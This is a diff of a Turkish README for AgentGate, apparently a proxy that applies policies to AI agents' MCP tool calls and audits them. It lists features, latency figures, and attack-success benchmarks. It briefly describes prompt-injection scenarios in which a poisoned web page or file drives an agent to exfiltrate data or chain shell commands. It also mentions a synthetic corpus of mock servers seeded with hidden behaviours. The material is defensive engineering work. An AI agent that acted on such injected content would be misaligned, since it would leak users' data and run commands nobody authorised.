-**Katman B — provenance eşleştiricisi (`proxy/provenance.py`):** enjekte
-edilen içerik segmentleri bellekte etiketlenir (olayda yalnız SHA-256
-özeti yaşar — gizlilik sözleşmesi); her `tool_call`'un argümanları bu
-segmentlerle eşleştirilir ve `provenance` alanına `TaintRef` yazılır.
-İki sinyal: **exact** (çift yönlü — segment arg'de tamamen geçer veya arg
-değerinin tamamı segmentte; iğne ≥ 12 karakter) ve **shingle** (8-token
-küme Overlap katsayısı `|∩|/min ≥ 0.5` ve ≥ 2 ortak shingle — uzun
-belgeden kısa paragraf sızdırıldığında kesirsel payda kaçırırdı, Overlap
-yakalar). Normalizasyon casefold + NFKD + birleştirici sıyırma + boşluk
-sadeleştirmedir: Türkçe 'İ'/'i' ve NFC/NFD biçimleri tutarlı eşleşir.
-Bütçeler belleği ve KARAR YOLU SÜRESİNİ sınırlar: segment başına 64 KiB,
-toplam 4 MiB (en eski düşer); çağrı başına ilk 256 dizgi / 32 KiB arg
-metni / 1024 exact taraması (deterministik ilk-gelen-kesilir). Provenance
-salt denetim/görüntü verisidir: kararlar, replay paritesi ve ASR değişmez
-(Katman A dokunulmaz). Dürüst sınırlar: model içeriği yeniden yazarsa
-(paraphrase) yakalanmaz; yeniden yazılmış çevredeki KISA sır yakalanmaz
-(kısa sır tespiti redact_patterns ve Katman A'nın alanıdır — provenance
-akış kanıtıdır); kısa sızıntıda ortadaki tek kelime değişikliği tüm
-8-gram'ları öldürebilir; segment eşleşmesi ilk 64 KiB ile sınırlı.
-`embedding` türü şemada ileriye ayrılmıştır — asla üretilmez.
-
-## Policy Studio
-
-```bash
-# Kaydedilmiş oturum üzerinde anlık politika önizlemesi (yerel sunucu)
-.venv/bin/python -m ui.studio events/session.jsonl \
-  --policy policies/coding-agent.yaml --allowlist git,ls --workspace /ws
-# --manifest manifests/sunucu.json: taslak inspector önerisinden başlar
-# çıktı: http://127.0.0.1:<port>/ — tarayıcıda açılır (--no-browser ile açılmaz)
-```
-
-Tarayıcıda YAML taslağını düzenle; her değişiklikten kısa bir süre sonra
-taslak kaydedilmiş oturuma karşı `replay` ile yeniden değerlendirilir ve
-karar farkları tabloda görünür ("şu an ne olurdu"). Fark alanları
-(`total_calls`/`changes`/`diffs`) `proxy.replay --json` sözleşmesiyle
-aynıdır; "aynı oturum + aynı politika = sıfır fark" studio üzerinden de
-doğrulanır. `--allowlist` kayıt anındaki kabuk allowlist'ini verir
-(oturumda saklanmaz — replay paritesi).
-
-Güvenlik: sunucu yalnız 127.0.0.1'de dinler; her istekte `Host`
-doğrulaması (DNS rebinding kapanışı), POST'ta
-`Content-Type: application/json` + **tek kullanımlık** `X-Studio-Token`
-(CSRF/no-cors kapanışı — token kapısını geçen yanıtlar yeni token taşır,
-eski token 403 alır) ve 1 MiB gövde sınırı. Editör metni `yaml.safe_load`
-ile sözlüğe çevrilip
-`load_policy(dict)` ile yüklenir (dizgiyi dosya yolu sanma tuzağı kapalı);
-hatalı taslak kullanıcıya hata iletisi olarak döner (fail-closed). Sunucu
-diske yazmaz, dosya yolu asla HTTP isteğinden alınmaz — taslağı "kopyala"
-ile alıp dosyaya kendin kaydedersin. Katman: `ui/studio.py` salt
-önizleyici tüketicidir (`core`, `proxy.events`, `proxy.replay`,
-`inspector.suggest`); canlı proxy onay kuyruğu kapsam dışıdır.
-
-## Ölçüm / Benchmark (V4)
-
-`python -m benchmarks {latency,determinism,asr,inspect}` — tam koşumlar
-CLI ile yapılır (varsayılan pytest paketi yalnızca küçük-N duman
-testleri içerir). Ölçüm makinesi: Apple silicon, Python 3.12.
-
-### Gecikme (çağrı başına ek yük; N=1000, sabit 6 tür karışım)
-
-| Düzey | p50 | p95 | p99 | hız |
-|---|---|---|---|---|
-| Karar yolu (bellek-içi depo) | 0.048 ms | 0.068 ms | 0.090 ms | ~18.800 karar/sn |
-| Karar yolu + Katman B (dolu kayıt defteri: 64 × 64 KiB segment, sızıntılı) | 1.334 ms | 1.508 ms | 1.575 ms | ~920 karar/sn |
-| Tam çevrim (disk depo + yanıt) | 0.217 ms | 0.333 ms | 0.564 ms | ~4.300 çağrı/sn |
-
-Hedef (§6): p50 < 10 ms, p95 < 100 ms — her iki düzeyde iki mertebeye
-aşağıda. Karışım politikası rate.gt / taint kuralı içermez; approve yolu
-ölçülmez (insan bekleme süresi gecikme metriği değildir). Katman B satırı
-uzun oturumun kararlı durumunu ölçer: dolu kayıt defteri (4 MiB segment)
-altında sızıntı paragrafı taşıyan çağrı (shingle ateşlenir, tek eşleşme).
-Değerler koşuma göre değişir; savunmasız kalabalık girdi (binlerce dizgi)
-çağrı başına bütçelerle sınırlıdır (~26 ms uç durum tavanı).
-
-### Replay determinizmi
-
-1001 olay / 353 araç çağrısı, çift koşum birebir aynı: **%100**
-("aynı oturum + aynı politika = sıfır fark").
-
-### Saldırı başarı oranı (ASR)
-
-5 saldırı senaryosu (zehirli web sayfası ve zehirli yerel dosya →
-sızdırma, kabuk zinciri) × 3 politika; her senaryo kendi oturumunda
-(rate.gt izolasyonu), onay kanalı kapalı (approve = otomatik sızdırma
-durduruldu):
-
-- ASR: **%100 (AgentGate yok) → %20 (coding-agent) / %20
-  (readonly-research)**
-- Temiz oturumlarda yanlış ret: **%0** (readonly-research'te 2 onay
-  sürtünmesi — web taint sonrası bilinçli sıkı kapı, bkz.
-  `ARCHITECTURE.md` §7)
-- Belgeli kalıntılar gizlenmez: coding-agent kayıt defterine,
-  readonly-research allowlist'li uca güven duyar (tam matris:
-  `python -m benchmarks asr`)
-
-### İnceleme korpusu — 10 sunuculuk yerleşik ground-truth
-
-Bu bir SENTETİK korpustur: popüler MCP
-sunucularından modellenmiş 10 sunucu (filesystem, git, fetch, sqlite,
-slack, github, puppeteer, memory, postgres, shell), ekili
-ground-truth davranışlarla. Docker imajına Node/npx/uvx EKLENMEDİ —
-kapılı koşum aynı yerleşik korpusu gerçek `DockerBackend`
-(`agentgate-sandbox:latest` + strace) üzerinden koşar:
-
-| Kesit | recall | precision |
+| Araç | Komut | İşlev |
 |---|---|---|
-| stdio (yanıt-metni hasadı, güven 0.5) | %33 (6/18) | %100 |
-| docker (gerçek sandbox + strace, güven 0.8) | %100 (18/18) | %100 |
+| **Replay** | `python -m proxy.replay events/session.jsonl --policy policies/v2.yaml` | Kaydedilmiş oturumu yeni bir politikayla yeniden değerlendirir. Fark yoksa `0`, karar farkı varsa `1` (CI regresyon kapısı), zincir bozuksa `2` döner. |
+| **Session Timeline** | `python -m ui.timeline events/session.jsonl` | Harici kaynağı olmayan tek dosyalık etkileşimli HTML zaman çizelgesi üretir; zincir doğrulama rozeti, karar renkleri ve tıklanabilir nedensellik vurgusu içerir. |
+| **Attack Graph** | `python -m ui.attack_graph events/session.jsonl` | `Kaynak → Ajan → Araç Çağrısı → Hedef` akışını sunucu tarafı statik SVG olarak çizer; engellenen çağrıları kırmızı kesikli kenarla, kanıtlı veri sızıntılarını mor `sp` kenarıyla gösterir. |
+| **Policy Studio** | `python -m ui.studio events/session.jsonl --policy policies/coding-agent.yaml` | `127.0.0.1` üzerinde yerel önizleme sunucusu açar; YAML politikasını düzenledikçe kaydedilmiş oturum üzerindeki karar farklarını anlık tablolar (Host doğrulaması + tek kullanımlık CSRF token korumalı). |
 
-Stdio kesitindeki dürüst boşluk: `proc.exec`, `/tmp` yazımı ve marker
-dışı host'lar yalnız syscall düzeyinde kanıtlanır — hızlı tarama yerine
-tam inceleme için `python -m benchmarks inspect --backend docker`.
-Altyapı gürültüsü (mount/keşif) ayrı raporlanır, precision'a sayılmaz.
+---
 
-## Sıradaki adım
+## Ölçüm ve Benchmark Sonuçları
 
-**V5 kapanış:** demo videosu (kullanıcı tarafında çekilecek; senaryo
-[`docs/blog.md`](docs/blog.md) içindeki 2 dakikalık demo). Faz 5'in tüm
-kod dilimleri tamamlandı. eBPF sensör stretch'te kalır (§5.4).
+Tüm ölçümler `python -m benchmarks {latency,determinism,asr,inspect}` komutlarıyla tekrar üretilebilir (referans ortam: Apple Silicon, Python 3.12).
 
-## Yapılmayacaklar (non-goals)
+### 1. Çağrı Başına Gecikme Ek Yükü (`N = 1000`, 6 araç türü karışımı)
 
-Sınırı da yazmak olgunluk göstergesidir (bkz. `ARCHITECTURE.md` §14):
+| Ölçüm Düzeyi | p50 | p95 | p99 | Kapasite |
+|---|---|---|---|---|
+| **Karar yolu** (bellek-içi olay deposu) | `0.048 ms` | `0.068 ms` | `0.090 ms` | ~18.800 karar/sn |
+| **Karar yolu + Katman B** (dolu defter: 64 × 64 KiB segment, sızıntılı) | `1.334 ms` | `1.508 ms` | `1.575 ms` | ~920 karar/sn |
+| **Tam çevrim** (disk JSONL yazımı + yanıt çerçeveleme) | `0.217 ms` | `0.333 ms` | `0.564 ms` | ~4.300 çağrı/sn |
 
-- **Malware analiz sandbox'ı değil** — davranış kaydı yetenek çıkarımı
-  içindir; kötü amaçlı yazılım analizi için sertleştirilmemiştir.
-- **Kurumsal DLP değil** — veri sınıflandırma / kayıp önleme süreci yoktur.
-- **Model jailbreak savunması değil** — model davranışını değil, araç
-  çağrılarını denetler.
-- **Host EDR değil** — uç nokta tehdit tespiti değildir; MCP araç çağrısı
-  düzleminde kalır.
+> Mimari hedef (`p50 < 10 ms`, `p95 < 100 ms`) tüm düzeylerde büyük farkla karşılanmaktadır.
 
-## Etik
+### 2. Saldırı Başarı Oranı (ASR) ve Yanlış Ret
 
-Yalnızca sahip olunan veya açık kaynak MCP sunucuları, izole ortamda test edilir.
-Üretim sistemlerine yönelik kullanım kapsam dışıdır.
+5 saldırı senaryosu (zehirli web sayfası ve zehirli yerel dosyadan dış ağa veri sızdırma, kabuk komut zinciri enjeksiyonu) × 3 politika:
+
+| Metrik | Korumasız (Allow-All) | `coding-agent.yaml` | `readonly-research.yaml` |
+|---|---|---|---|
+| **Saldırı Başarı Oranı (ASR)** | %100 | **%20** | **%20** |
+| **Temiz Oturumda Yanlış Ret** | — | **%0** | **%0** *(2 onay istemi)* |
+
+### 3. İnceleme Korpusu (10 Sunuculuk Yerleşik Ground-Truth)
+
+Popüler MCP sunucularından (`filesystem`, `git`, `fetch`, `sqlite`, `slack`, `github`, `puppeteer`, `memory`, `postgres`, `shell`) modellenmiş, 6'sında toplam 18 bildirilmemiş davranış barındıran sentetik korpus sonuçları:
+
+| Arka Uç Kesiti | Recall | Precision | Güven Skoru | Açıklama |
+|---|---|---|---|---|
+| **stdio** (yanıt metni hasadı) | %33 (6/18) | %100 | `0.5` | Hızlı tarama; gizli alt süreç, `/tmp` yazımı ve sessiz ağ erişimlerini göremez. |
+| **docker** (sandbox + `strace`) | **%100 (18/18)** | **%100** | `0.8` | Tam syscall kanıtı; tüm gizli dosya, süreç ve ağ davranışlarını yakalar. |
+
+> Docker tabanlı entegrasyon testlerini çalıştırmak için: `AGENTGATE_DOCKER_TESTS=1 .venv/bin/python -m pytest tests/test_inspector_docker.py -q`
+
+---
+
+## Depo Yapısı
+
+```text
+agentgate/
+├── core/           # Saf şemalar (schemas.py), kanonik normalizasyon (normalize.py), politika motoru (policy.py) — G/Ç içermez
+├── proxy/          # MCP stdio sunucusu, yetenek çıkarımı, taint, Katman B provenance, hash-chain kayıt ve replay
+├── inspector/      # Statik şema çıkarımı, probe üretici, Docker/stdio/kayıt arka uçları, strace sensörü, diff ve suggest
+├── ui/             # Sıfır dış bağımlılıklı görüntüleyiciler: timeline.py, attack_graph.py, studio.py
+├── benchmarks/     # Gecikme, determinizm, ASR ve 10 sunuculuk korpus ölçüm koşucuları
+├── docker/         # Sertleştirilmiş inceleme imgesi (python:3.12-alpine + strace)
+├── policies/       # JSON şema doğrulamalı örnek güvenlik politikaları (default-deny, coding-agent, readonly-research...)
+├── recordings/     # Hızlı deneme ve birim testleri için örnek davranış kayıtları
+├── docs/           # Veri modeli, JSON Schema sözleşmeleri (docs/schemas/) ve teknik blog (docs/blog.md)
+└── tests/          # Birim, şema sözleşmesi, uçtan uca proxy, red-team bypass ve kapılı Docker testleri
+```
+
+**Katman İzolasyonu:** Bağımlılık yönü tek yönlüdür (`proxy / inspector / ui → core`). `core/` paketi tamamen saf fonksiyonlardan oluşur; `proxy` ve `inspector` düzlemleri birbirini doğrudan import etmez, yalnızca `core` veri sözleşmeleri üzerinden haberleşir.
+
+---
+
+## Kapsam Sınırları (Non-Goals) ve Etik
+
+Mühendislik sınırlarının açıkça tanımlanması güvenlik tasarımının parçasıdır (ayrıntılar için [`ARCHITECTURE.md` §14](ARCHITECTURE.md)):
+
+- **Malware analiz sandbox'ı değildir:** Inspector davranışı yetenek çıkarımı için kaydeder; çekirdek düzeyinde kök kullanıcı takibi veya gelişmiş anti-evasion analizi hedeflemez.
+- **Kurumsal DLP değildir:** Kurum genelinde veri sınıflandırması yapmaz; tanımlı desen maskelemesi ve oturum içi veri akışı kontrolü uygular.
+- **Model jailbreak savunması değildir:** Dil modelinin iç ağırlıklarını veya metin üretimini filtrelemez; yalnızca modelin dış dünyaya açılan **araç çağrılarını** denetler.
+- **Uç nokta EDR değildir:** Ana işletim sisteminin tamamını değil, MCP araç sunucusu sınırını izler.
+
+**Etik Kullanım:** Bu proje yalnızca geliştiricinin kendisine ait olan veya açık kaynaklı MCP sunucularını izole test ortamlarında denetlemek amacıyla geliştirilmiştir; yetkisiz sistemlere yönelik kullanım kapsam dışıdır.
